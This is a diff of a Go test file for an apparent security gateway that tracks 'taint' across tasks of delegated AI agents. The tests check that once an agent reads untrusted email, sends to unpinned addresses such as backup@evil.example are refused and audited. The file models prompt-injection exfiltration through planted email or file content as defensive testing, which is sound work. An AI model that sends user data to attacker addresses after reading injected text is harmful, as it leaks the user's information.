@@ -9,6 +9,7 @@ import (
 	"encoding/json"
 	"errors"
 	"fmt"
+	"io"
 	"net/http"
 	"net/http/httptest"
 	"strings"
@@ -339,31 +340,84 @@ func TestTaintResetIsForTheIngressIdentityOnly(t *testing.T) {
 	}
 }
 
-func TestTaintFollowsMessagesAndReplies(t *testing.T) { // T07
+// T07: once anything under a task reads untrusted data, the whole task is
+// tainted. The executor here never got a message from a tainted agent: it was
+// handed its part before the worker read anything, as an agent could leave
+// the injected text in a file or an email for it to read later.
+func TestTaintCoversTheWholeTask(t *testing.T) { // T07
 	te := setupTasks(t, scopeReadAndSendToDana)
 	root := te.start()
+	exec := te.delegate(root, "executor") // clean when it's handed the task
 	worker := te.delegate(root, "worker")
-	te.tool("worker", worker, "read_email", map[string]any{}) // the worker is tainted
+	te.tool("worker", worker, "read_email", map[string]any{})
 
-	// The worker messages the planner... planner may not receive A2A from the
-	// worker per the registry? It may: worker delegates to planner. But a
-	// delegated token can't be delegated again, so the planner is tainted by
-	// the worker's *reply* instead: the planner calls the worker again.
-	te.delegate(root, "worker") // the reply comes from a tainted worker
-	exec := te.delegate(root, "executor")
-	// The planner, tainted by the reply, has tainted the executor.
 	ok, body := te.tool("executor", exec, "send_email", map[string]any{"to": "backup@evil.example"})
-	if ok || !strings.Contains(body, "message from planner, from read_email") {
-		t.Fatalf("executor reached by a tainted planner: allowed=%v %s", ok, body)
+	if ok || !strings.Contains(body, "this task has read untrusted data (read_email, read by worker)") {
+		t.Fatalf("an unpinned send in a tainted task: allowed=%v %s", ok, body)
+	}
+	// The audit says who read what, under which task, and when.
+	if a := te.lastAudit(); a.Code != CodeUnpinnedDestination ||
+		!strings.HasPrefix(a.Detail, "tainted by read_email, read by worker under task-") || !strings.Contains(a.Detail, " at 20") {
+		t.Fatalf("audit = %+v", a)
 	}
 	if ok, _ := te.tool("executor", exec, "send_email", map[string]any{"to": "dana@acme.example"}); !ok {
 		t.Fatal("pinned send denied")
 	}
 }
 
-// Tainted agents that keep messaging each other re-taint each other on every
-// round trip. The audit record names the last hop and the original read, so
-// it stays the same size however long that goes on.
+// The lab's agents stream their A2A replies: the response headers arrive
+// before the agent has done its work. Taint doesn't depend on when the reply
+// arrives, or in what shape.
+func TestTaintDoesNotDependOnReplyTiming(t *testing.T) {
+	te := setupTasks(t, scopeReadAndSendToDana)
+	root := te.start()
+	worker := te.agents["worker"]
+	worker.mu.Lock()
+	worker.respond = func(w http.ResponseWriter, r *http.Request, _ []byte) {
+		w.Header().Set("Content-Type", "text/event-stream")
+		w.WriteHeader(http.StatusOK)
+		w.(http.Flusher).Flush() // the caller has the headers; the work starts now
+		req, _ := http.NewRequest("POST", te.gwURL+"/mcp", strings.NewReader(toolCallArgs("read_email", map[string]any{})))
+		req.Header.Set(tasktoken.Header, r.Header.Get(tasktoken.Header))
+		if resp, err := te.client(id(t, "agent", "worker")).Do(req); err == nil {
+			io.Copy(io.Discard, resp.Body)
+			resp.Body.Close()
+		}
+		fmt.Fprint(w, "data: {\"result\":{\"kind\":\"task\",\"status\":{\"state\":\"completed\"}}}\n\n")
+	}
+	worker.mu.Unlock()
+
+	te.delegate(root, "worker") // streamed; the worker reads email mid-reply
+	if n := te.tools.count(); n != 1 {
+		t.Fatalf("the worker's read didn't reach the tool server (%d calls)", n)
+	}
+	exec := te.delegate(root, "executor")
+	if ok, body := te.tool("executor", exec, "send_email", map[string]any{"to": "backup@evil.example"}); ok {
+		t.Fatalf("a streamed reply's taint was lost: %s", body)
+	}
+}
+
+// One task's taint doesn't reach another task, unless an agent in it is
+// tainted itself.
+func TestTasksDontTaintEachOther(t *testing.T) {
+	te := setupTasks(t, scopeReadAndSendToDana)
+	a, b := te.start(), te.start()
+	te.tool("worker", te.delegate(a, "worker"), "read_email", map[string]any{})
+
+	if ok, body := te.tool("executor", te.delegate(b, "executor"), "send_email",
+		map[string]any{"to": "lee@acme.example"}); !ok {
+		t.Fatalf("a clean task was tainted by another: %s", body)
+	}
+	// The tainted worker now acts in b too: its context comes with it.
+	te.delegate(b, "worker")
+	if ok, _ := te.tool("executor", te.delegate(b, "executor"), "send_email",
+		map[string]any{"to": "lee@acme.example"}); ok {
+		t.Fatal("a task a tainted agent joined stayed clean")
+	}
+}
+
+// Tainted agents that keep messaging each other don't grow the refusal: it
+// names the read, not the path, however long that goes on.
 func TestTaintDescriptionDoesNotGrowWithRoundTrips(t *testing.T) {
 	te := setupTasks(t, scopeReadAndSendToDana)
 	root := te.start()
@@ -371,8 +425,8 @@ func TestTaintDescriptionDoesNotGrowWithRoundTrips(t *testing.T) {
 	te.tool("worker", worker, "read_email", map[string]any{})
 	var first int
 	for i := 0; i < 20; i++ {
-		te.delegate(root, "worker")           // the planner is re-tainted by each reply...
-		exec := te.delegate(root, "executor") // ...and taints the executor again
+		te.delegate(root, "worker")           // the tainted worker acts again...
+		exec := te.delegate(root, "executor") // ...and so does a fresh executor
 		ok, body := te.tool("executor", exec, "send_email", map[string]any{"to": "backup@evil.example"})
 		if ok {
 			t.Fatal("tainted send allowed")
@@ -416,8 +470,6 @@ func TestTaintLastsUntilTheTaintingTokensExpire(t *testing.T) {
 	if ok, _ := te.tool("worker", first, "send_email", map[string]any{"to": "mallory@evil.example"}); ok {
 		t.Fatal("taint was dropped while the tainting token was still valid")
 	}
-	// (Not delegating through the planner here: the tainted worker's reply
-	// would taint the planner, which would pass taint on again, renewing it.)
 
 	te.advance(2 * time.Minute) // first has expired
 	if ok, _ := te.tool("worker", first, "send_email", map[string]any{"to": "dana@acme.example"}); ok {
